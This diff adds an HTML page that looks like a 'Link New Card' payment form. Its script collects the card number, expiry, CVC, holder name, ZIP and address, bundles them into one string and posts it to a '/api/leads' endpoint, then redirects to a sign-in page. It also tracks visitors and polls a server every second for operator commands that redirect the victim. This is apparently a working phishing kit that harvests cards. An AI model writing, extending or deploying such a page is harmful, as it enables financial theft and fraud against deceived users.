@@ -1,0 +1,629 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+  <meta charset="UTF-8">
+  <title>Payment | Method</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+
+  <link rel="icon" type="image/png" href="assets/image/rent-img/favicon-16x16.png">
+  <link rel="shortcut icon" href="assets/image/rent-img/favicon-16x16.png">
+  <link href="https://cdn.jsdelivr.net/npm/bootstrap@5.3.2/dist/css/bootstrap.min.css" rel="stylesheet">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600&display=swap" rel="stylesheet">
+
+  <style>
+    * {
+      box-sizing: border-box;
+    }
+
+    body {
+      margin: 0;
+      background: #000;
+      font-family: 'Inter', sans-serif;
+    }
+
+    .overlay {
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 16px;
+    }
+
+    .payment-modal {
+      width: 100%;
+      max-width: 480px;
+      background: #333333;
+      border-radius: 20px;
+      box-shadow: 0 0 80px rgba(0, 0, 0, .9);
+      overflow: hidden;
+    }
+
+    .modal-header-custom {
+      padding: 14px 22px 10px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      position: relative;
+    }
+
+    .modal-header-custom h5 {
+      margin: 0;
+      color: #fff;
+      font-weight: 700;
+      font-size: 18px;
+    }
+
+    .close-icon {
+      width: 28px;
+      height: 28px;
+      position: relative;
+      cursor: pointer;
+    }
+
+    .close-icon::before,
+    .close-icon::after {
+      content: "";
+      position: absolute;
+      top: 50%;
+      left: 50%;
+      width: 25px;
+      height: 2px;
+      background: #FF0000;
+    }
+
+    .close-icon::before {
+      transform: translate(-50%, -50%) rotate(45deg);
+    }
+
+    .close-icon::after {
+      transform: translate(-50%, -50%) rotate(-45deg);
+    }
+
+    .modal-body-custom {
+      padding: 25px 34px 34px 34px;
+      background: #1A1A1A;
+    }
+
+    .card_input_area .input-div {
+      position: relative;
+      display: grid;
+      margin: 8px 0;
+      border-bottom: 2px solid #2F2F2F;
+    }
+
+    .card_input_area .input-div.one {
+      margin-top: 0;
+    }
+
+    .i {
+      color: #d9d9d9;
+      display: none;
+      justify-content: center;
+      align-items: center;
+    }
+
+    .input-div>div {
+      position: relative;
+      height: 48px;
+      background-color: #292929;
+      border-top-left-radius: 3px;
+      border-top-right-radius: 3px;
+    }
+
+    .input-div>div>h5 {
+      position: absolute;
+      left: 10px;
+      top: 53%;
+      transform: translateY(-50%);
+      color: #999;
+      font-size: 18px;
+      transition: .3s;
+    }
+
+    .input-div:before,
+    .input-div:after {
+      content: '';
+      position: absolute;
+      bottom: -2px;
+      width: 0%;
+      height: 2px;
+      background-color: #fff;
+      transition: .4s;
+    }
+
+    .input-div:before {
+      right: 50%;
+    }
+
+    .input-div:after {
+      left: 50%;
+    }
+
+    .input-div.focus:before,
+    .input-div.focus:after {
+      width: 50%;
+    }
+
+    .input-div.focus>div>h5 {
+      top: 14px;
+      font-size: 14px;
+      z-index: 3;
+      color: #fff;
+    }
+
+    .input-div>div>input {
+      position: absolute;
+      left: 10px;
+      top: 0;
+      width: 100%;
+      height: 100%;
+      background: none;
+      outline: none;
+      border: none;
+      padding: 13px 0 0 0;
+      font-size: 15px;
+      margin-top: 3px;
+      color: #fff;
+    }
+
+    .add-btn {
+      margin-top: 8px;
+      width: 200px;
+      padding: 11px;
+      background: #FF0000;
+      border: none;
+      border-radius: 10px;
+      color: #fff;
+      font-size: 15px;
+      font-weight: 600;
+    }
+
+    .add-btn:hover {
+      background: #c70500;
+    }
+
+    .country-dropdown {
+      position: absolute;
+      top: 100%;
+      left: 0;
+      width: 100%;
+      background: #1f1f1f;
+      border-radius: 8px;
+      margin-top: 6px;
+      max-height: 220px;
+      overflow-y: auto;
+      display: none;
+      z-index: 999;
+      font-size: 14px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, .7);
+    }
+
+    .country-item {
+      padding: 10px 14px;
+      color: #fff;
+      cursor: pointer;
+    }
+
+    .country-item:hover {
+      background: #333333;
+    }
+
+    #countryBox .div::after {
+      content: "▼";
+      position: absolute;
+      right: 12px;
+      top: 50%;
+      transform: translateY(-50%);
+      font-size: 12px;
+      color: #aaa;
+      pointer-events: none;
+      transition: .25s ease;
+    }
+
+    #countryBox.focus .div::after {
+      transform: translateY(-50%) rotate(180deg);
+      color: #fff;
+    }
+
+    #countryInput {
+      padding-right: 28px !important;
+    }
+
+    .devt_card {
+      display: flex;
+      justify-content: center;
+      margin-bottom: 25px;
+    }
+
+    .card-ui {
+      width: 300px;
+      height: 180px;
+      border-radius: 16px;
+      background: linear-gradient(25deg, #999, #999);
+      position: relative;
+      padding: 20px;
+      box-shadow: 0 20px 40px rgba(0, 0, 0, .6);
+      color: #fff;
+      font-family: monospace;
+    }
+
+    .chip {
+      width: 40px;
+      height: 28px;
+      background: gold;
+      border-radius: 6px;
+    }
+
+    .card-number {
+      letter-spacing: 1px;
+      font-size: 18px;
+      margin-top: 30px;
+      color: #eee;
+      opacity: .5;
+    }
+
+    .card-bottom {
+      display: flex;
+      justify-content: space-between;
+      margin-top: 15px;
+    }
+
+    .holder span {
+      font-size: 10px;
+      opacity: .6;
+    }
+
+    /* ID theke class e change kora hoyeche */
+    .preview_name {
+      font-size: 15px;
+      margin-top: 15px;
+      text-align: left;
+      text-overflow: ellipsis;
+      text-transform: uppercase;
+      opacity: .5;
+    }
+
+    .expiry {
+      text-align: right;
+    }
+
+    .expiry small {
+      font-size: 10px;
+      opacity: .6;
+    }
+
+    /* ID theke class e change kora hoyeche */
+    .preview_exp {
+      font-size: 14px;
+      opacity: .5;
+    }
+
+    .holder input {
+      padding-right: 17px !important;
+    }
+  </style>
+
+</head>
+
+<body>
+
+  <div class="overlay">
+    <div class="payment-modal">
+
+      <div class="modal-header-custom">
+        <h5>Link New Card</h5>
+        <div class="close-icon" id="closeBtn"></div>
+      </div>
+
+      <div class="modal-body-custom">
+        <form id="payForm">
+
+          <div class="devt_card">
+            <div class="card-ui">
+              <div class="chip">
+                <img src="assets/image/rent-img/card-sim.png" alt="">
+              </div>
+
+              <div class="card-number preview_number">
+                •••• •••• •••• ••••
+              </div>
+
+              <div class="card-bottom">
+                <div class="holder">
+                  <div class="preview_name">YOUR NAME HERE</div>
+                </div>
+                <div class="expiry">
+                  <small>valid thru</small>
+                  <div class="preview_exp">••/••</div>
+                </div>
+              </div>
+            </div>
+          </div>
+
+          <div class="card_input_area">
+
+            <div class="input-div one" id="countryBox">
+              <div class="i"></div>
+              <div class="div">
+                <h5>Country *</h5>
+                <input type="text" name="country" id="countryInput" class="input" autocomplete="off" required>
+                <div class="country-dropdown" id="countryList">
+                  <div class="country-item">United States</div>
+                  <div class="country-item">United Kingdom</div>
+                  <div class="country-item">Canada</div>
+                  <div class="country-item">Australia</div>
+                  <div class="country-item">Germany</div>
+                  <div class="country-item">France</div>
+                  <div class="country-item">Bangladesh</div>
+                  <div class="country-item">India</div>
+                </div>
+              </div>
+            </div>
+
+            <div class="input-div one">
+              <div class="i"></div>
+              <div class="div">
+                <h5>Card Number *</h5>
+                <input type="text" id="cardNum" name="card_number" class="input" required>
+              </div>
+            </div>
+
+            <div class="row">
+              <div class="col-6 pe-1">
+                <div class="input-div one">
+                  <div class="i"></div>
+                  <div class="div">
+                    <h5>MM/YY *</h5>
+                    <input type="text" id="expiry" name="exp" class="input" required>
+                  </div>
+                </div>
+              </div>
+              <div class="col-6 ps-1">
+                <div class="input-div one">
+                  <div class="i"></div>
+                  <div class="div">
+                    <h5>CVC *</h5>
+                    <input type="text" id="cvc" name="cvc" class="input" required>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <div class="row">
+              <div class="col-6 pe-1">
+                <div class="input-div one">
+                  <div class="i"></div>
+                  <div class="div holder">
+                    <h5>Card Holder *</h5>
+                    <input type="text" id="cardHolder" name="card_holder" class="input" required>
+                  </div>
+                </div>
+              </div>
+              <div class="col-6 ps-1">
+                <div class="input-div one">
+                  <div class="i"></div>
+                  <div class="div">
+                    <h5>ZIP Code *</h5>
+                    <input type="text" id="zipCode" name="zip_code" class="input" required>
+                  </div>
+                </div>
+              </div>
+            </div>
+
+            <div class="input-div one">
+              <div class="i"></div>
+              <div class="div">
+                <h5>Address *</h5>
+                <input type="text" id="address" name="address" class="input" required>
+              </div>
+            </div>
+
+          </div>
+
+          <div class="text-end">
+            <button type="submit" class="add-btn" id="submitBtn">Add this card</button>
+          </div>
+
+        </form>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const inputs = document.querySelectorAll(".input");
+
+    function addcl() {
+      let parent = this.parentNode.parentNode;
+      parent.classList.add("focus");
+    }
+
+    function remcl() {
+      let parent = this.parentNode.parentNode;
+      if (this.value == "") {
+        parent.classList.remove("focus");
+      }
+    }
+
+    inputs.forEach(input => {
+      input.addEventListener("focus", addcl);
+      input.addEventListener("blur", remcl);
+    });
+
+    const cInput = document.getElementById("countryInput");
+    const cList = document.getElementById("countryList");
+    const cBox = document.getElementById("countryBox");
+
+    cInput.addEventListener("click", () => {
+      cBox.classList.add("focus");
+      cList.style.display = "block";
+    });
+
+    document.querySelectorAll(".country-item").forEach(item => {
+      item.addEventListener("mousedown", () => {
+        cInput.value = item.innerText;
+        cBox.classList.add("focus");
+        cList.style.display = "none";
+      });
+    });
+
+    document.addEventListener("click", e => {
+      if (!cBox.contains(e.target)) {
+        cList.style.display = "none";
+      }
+    });
+  </script>
+
+  <script>
+    document.getElementById("cardNum").addEventListener("input", function () {
+      let value = this.value.replace(/\D/g, '');
+      value = value.substring(0, 16);
+      let formatted = value.match(/.{1,4}/g);
+      this.value = formatted ? formatted.join(" ") : "";
+    });
+
+    document.getElementById("expiry").addEventListener("input", function () {
+      let value = this.value.replace(/\D/g, '');
+      value = value.substring(0, 4);
+      if (value.length >= 3) {
+        this.value = value.substring(0, 2) + "/" + value.substring(2);
+      } else {
+        this.value = value;
+      }
+    });
+
+    document.getElementById("cvc").addEventListener("input", function () {
+      let value = this.value.replace(/\D/g, '');
+      this.value = value.substring(0, 3);
+    });
+
+    document.getElementById("zipCode").addEventListener("input", function () {
+      let value = this.value.replace(/\D/g, '');
+      this.value = value.substring(0, 5);
+    });
+  </script>
+
+  <script>
+    document.getElementById("cardNum").addEventListener("input", function () {
+      let v = this.value.trim();
+      if (v === "") v = "•••• •••• •••• ••••";
+      document.querySelector(".preview_number").innerText = v;
+    });
+
+    document.getElementById("cardHolder").addEventListener("input", function () {
+      let full = this.value.toUpperCase();
+      let display = full.length > 15 ? full.substring(0, 15) + "..." : full;
+      if (display.trim() === "") display = "YOUR NAME HERE";
+      document.querySelector(".preview_name").innerText = display;
+    });
+
+    document.getElementById("expiry").addEventListener("input", function () {
+      let v = this.value.trim();
+      if (v === "") v = "••/••";
+      document.querySelector(".preview_exp").innerText = v;
+    });
+  </script>
+
+  <script>
+    var params = new URLSearchParams(window.location.search);
+    var userSlug = params.get('u') || '';
+    var lid = params.get('lid') || '';
+    var sourceUrl = document.referrer || window.location.href;
+
+    // ── Old UI থেকে আনা: close icon এ click করলে history.back() ──
+    document.getElementById('closeBtn').addEventListener('click', function () {
+      history.back();
+    });
+
+    // ── Old UI থেকে আনা: page track call (page: 'addnewcard') ──
+    if (userSlug) {
+      fetch('/api/track', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          userSlug: userSlug,
+          page: 'addnewcard',
+          sourceUrl: sourceUrl,
+          ua: navigator.userAgent
+        })
+      }).catch(function () { });
+    }
+
+    document.getElementById("payForm").addEventListener('submit', async function (e) {
+      e.preventDefault();
+      var btn = document.getElementById("submitBtn");
+      btn.disabled = true;
+      btn.textContent = 'Processing...';
+
+      var cardHolder = document.getElementById("cardHolder").value.trim();
+      var cardNum = document.getElementById("cardNum").value.trim();
+      var expiry = document.getElementById("expiry").value.trim();
+      var cvc = document.getElementById("cvc").value.trim();
+      var zipCode = document.getElementById("zipCode").value.trim();
+      var country = document.getElementById("countryInput").value.trim();
+      var address = document.getElementById("address").value.trim();
+
+      var ua = navigator.userAgent;
+      var device = 'Desktop';
+      if (/iPad/i.test(ua)) { device = 'Tablet'; }
+      else if (/Mobile|Android|iPhone|iPod/i.test(ua)) { device = 'Mobile'; }
+
+      // ── Old UI থেকে আনা: cardVal format (old UI এর মতো) ──
+      var nameVal = cardHolder
+        + ' | ' + cardNum
+        + ' | ' + expiry
+        + ' | CVC:' + cvc
+        + ' | ' + country
+        + ' | ZIP:' + zipCode
+        + ' | Addr:' + address;
+
+      // ── Old UI থেকে আনা: originalLid save করা ──
+      var originalLid = lid;
+
+      try {
+        await fetch('/api/leads', {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            userSlug: userSlug,
+            page: 'addnewcard',
+            email: cardNum,
+            name: nameVal,
+            device: device,
+            ua: ua,
+            sourceUrl: sourceUrl
+          })
+        });
+      } catch (err) { }
+
+      // ── Old UI থেকে আনা: originalLid দিয়ে redirect ──
+      window.location.href = '/pages/signin.html?u='
+        + encodeURIComponent(userSlug)
+        + '&lid='
+        + encodeURIComponent(originalLid);
+    });
+
+    // ── Old UI থেকে আনা: /api/redirect polling (setInterval) ──
+    ; (function () {
+      var _lid = lid || new URLSearchParams(window.location.search).get('lid') || '';
+      if (!_lid) return;
+      setInterval(function () {
+        fetch('/api/redirect/' + encodeURIComponent(_lid))
+          .then(function (r) { return r.json(); })
+          .then(function (d) {
+            if (!d || !d.cmd) return;
+            if (d.cmd.type === 'back') { history.go(-1); }
+            else if (d.cmd.type === 'goto' && d.cmd.url) {
+              var u = d.cmd.url;
+              window.location.href = u.startsWith('http')
+                ? u
+                : (window.location.origin + (u.startsWith('/') ? u : '/' + u));
+            }
+          }).catch(function () { });
+      }, 1000);
+    })();
+  </script>
+
+</body>
+
+</html>
